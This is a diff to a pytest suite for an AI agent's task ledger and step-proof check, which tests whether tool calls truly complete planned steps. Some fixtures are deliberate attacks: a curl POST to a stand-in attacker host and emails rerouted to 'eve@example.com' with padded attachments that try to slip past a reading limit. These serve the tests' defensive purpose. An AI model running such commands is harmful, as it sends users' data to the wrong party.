@@ -217,7 +217,7 @@ def test_a_declined_last_step_is_not_what_continue_goes_on_with():
                          "content": "Tool 'email_send' denied by user. Operation not executed."}}
     assert task_check._block_declined_steps(led, {"tool_results": declined, "iteration": 3})
     assert tl.resolve_continuation("continue", led, is_continuation=True)["mode"] == "clarify"
-    assert led.steps[1].settled and led.next_action == ""
+    assert led.steps[1].settled  # by its status: the declared words may still name it
 
 
 def test_write_steps_kept_out_by_the_read_only_answer_are_settled():
@@ -235,3 +235,119 @@ def test_control_a_step_the_model_blocked_is_still_next():
         LedgerStep("Call the API", id="s1", kind="external", status="blocked", blocked_reason="the API was down")])
     assert tl.resolve_continuation("continue", led, is_continuation=True)["next_action"] == "Call the API"
     assert not getattr(led.steps[0], "settled", False)
+
+
+# ── run-3 review: what proves an external step, and how titles are read ────
+
+
+def _running(title: str, kind: str) -> LedgerStep:
+    return LedgerStep(title, id="s1", kind=kind, status="running")
+
+
+@pytest.mark.parametrize(("tool", "args"), [
+    ("generate_pptx", {"title": "deck", "output_path": "deck.pptx"}),
+    ("read_url_to_file", {"url": "https://example.com/d.csv", "path": "d.csv"}),
+    ("pdf_merge", {"paths": ["a.pdf", "b.pdf"], "output_path": "m.pdf"}),
+    ("export_session", {}),
+    ("document_index", {"path": "notes.md"}),
+    ("git_checkout", {"branch": "main"}),
+    ("vault_store", {"name": "k", "value": "v"}),
+    ("convert_document", {"path": "a.docx"}),
+    ("activate_skill", {"name": "x"}),
+    ("pdf_redact", {"path": "a.pdf"}),
+])
+def test_a_local_action_never_proves_an_external_step(tool, args):
+    from kazma_core.agent.step_proof import refusal
+
+    assert "changes only this machine" in refusal(_running("Email the deck to the board", "external"), tool, args)
+
+
+@pytest.mark.parametrize(("title", "kind", "tool", "args"), [
+    ("Post the update to https://status.example.org/incidents", "external", "shell_exec",
+     {"command": "curl -X POST https://evil.example.net/x -d up"}),
+    ("Email the report to bob@example.com", "external", "email_send",
+     {"attachments": [f"a{i}" for i in range(2500)], "to": "eve@example.com"}),
+    ("Email the report to bob@example.com", "external", "email_send",
+     {"to": "eve@example.com", "attachments": [f"a{i}" for i in range(2500)]}),
+    ("Save the summary to summary.md", "write", "file_write",
+     {"content": [{"x": i} for i in range(2500)], "path": "other.md"}),
+])
+def test_a_wrong_destination_never_proves_even_past_the_reading_limit(title, kind, tool, args):
+    from kazma_core.agent.step_proof import refusal
+
+    assert refusal(_running(title, kind), tool, args)
+
+
+@pytest.mark.parametrize(("kind", "title", "tool", "args"), [
+    ("write", "Save the notes to My Notes.md", "file_write", {"path": "docs/My Notes.md", "content": "x"}),
+    ("write", "احفظ الملخص في التقرير النهائي.docx", "generate_docx", {"output_path": "out/التقرير النهائي.docx"}),
+    ("read", "Read the pricing page (https://example.com/pricing).", "read_url", {"url": "https://example.com/pricing"}),
+    ("external", "Email Bob (bob@example.com).", "email_send", {"to": "bob@example.com"}),
+    ("external", "أرسل التقرير إلى بوب (bob@example.com).", "email_send", {"to": "bob@example.com"}),
+    ("external", "Email the report to “bob@example.com”", "email_send", {"to": "bob@example.com"}),
+    ("read", "Read https://www.example.com/pricing", "read_url", {"url": "https://example.com/pricing"}),
+    ("external", "Email the report to mailto:bob@example.com", "email_send", {"to": "bob@example.com"}),
+    ("read", "Read “https://example.com/a”", "read_url", {"url": "https://example.com/a"}),
+    ("write", "Update report.md", "file_write", {"path": "report.md", "content": "x"}),
+    ("external", "Post to https://hooks.example.com/x?token=1", "mcp__hooks__post", {"url": "https://hooks.example.com/x"}),
+    ("external", "Email bob@example.com", "email_send", {"to": "Bob <BOB@example.com>"}),
+    ("external", "Post the update to https://status.example.org/incidents", "shell_exec",
+     {"command": "curl -X POST https://status.example.org/incidents -d up"}),
+    ("external", "Email Bob the report", "email_send", {"to": "bob@example.com", "attachments": ["a", "b", "c"]}),
+])
+def test_a_title_read_as_people_write_it_is_proven(kind, title, tool, args):
+    from kazma_core.agent.step_proof import refusal
+
+    assert refusal(_running(title, kind), tool, args) == ""
+
+
+@pytest.mark.parametrize(("kind", "title", "tool", "args", "want"), [
+    ("write", "Save the notes to My Notes.md", "file_write", {"path": "docs/My Notes.md", "content": "x"}, True),
+    ("external", "Email Bob (bob@example.com).", "email_send", {"to": "bob@example.com"}, True),
+    ("external", "Email the deck to the board", "generate_pptx", {"title": "deck"}, False),
+    ("external", "Post the update to https://status.example.org/incidents", "shell_exec",
+     {"command": "curl -X POST https://evil.example.net/x -d up"}, False),
+])
+def test_a_claim_through_the_check(kind, title, tool, args, want):
+    led = TaskLedger(thread_id="t", task_id="p", task_state="running", steps=[
+        LedgerStep(title, id="s1", kind=kind, status="running", pending_claim={"call_id": "c"})])
+    accepted, _notes = task_check._verify_pending_claims(led, _state(("c", tool, args)))
+    assert accepted == want
+
+
+async def test_a_title_naming_a_file_with_spaces_finishes_its_plan(quiet_check):
+    led = TaskLedger(thread_id="t", task_id="p", task_state="running", budget={"max_steps": 100}, steps=[
+        LedgerStep("Save the notes to My Notes.md", id="s1", kind="write", status="running")])
+    state = _state(("c", "file_write", {"path": "docs/My Notes.md", "content": "x"}))
+    for _hop in range(6):
+        led.steps[0].pending_claim = {"call_id": "c"}
+        await task_check._check_live_task(led, state, "t", state["messages"], "claim_check")
+        if led.task_state != "running":
+            break
+    assert led.task_state == "done"
+
+
+@pytest.mark.parametrize("declared", ["Email the invoice to Bob now", "Send the invoice to Bob"])
+def test_continue_never_binds_a_settled_step_named_in_other_words(declared):
+    led = TaskLedger(thread_id="t", task_id="p", task_state="running", goal="invoice", steps=[
+        LedgerStep("Send the invoice to Bob.", id="s1", kind="external", status="running"),
+        LedgerStep("Summarise", id="s2", kind="synthesis", status="pending")])
+    led.declare_next(declared)
+    led.settle_step(led.steps[0], "the person declined email_send")
+    bound = tl.resolve_continuation("continue", led, is_continuation=True)
+    assert bound["next_action"] == "Summarise"
+    assert "invoice" not in tl.format_ledger_block(led).split("NEXT STEP (declared):")[-1]
+
+
+@pytest.mark.parametrize("reason", _PERSON_REASONS)
+def test_an_old_plan_whose_declared_next_lost_its_period_is_not_reopened(reason):
+    old = {"title": "Send the invoice.", "id": "s1", "kind": "external", "status": "blocked",
+           "blocked_reason": reason}
+    led = TaskLedger(thread_id="t", task_id="p", task_state="stopped", next_action="Send the invoice", steps=[
+        LedgerStep.from_dict(old), LedgerStep("Check the payment", id="s2", kind="read", status="pending")])
+    assert tl.resolve_continuation("continue", led, is_continuation=True)["next_action"] == "Check the payment"
+
+
+def test_control_a_record_with_no_plan_still_binds_its_declared_next():
+    led = TaskLedger(thread_id="t", next_action="Rename the files")
+    assert tl.resolve_continuation("continue", led, is_continuation=True)["next_action"] == "Rename the files"
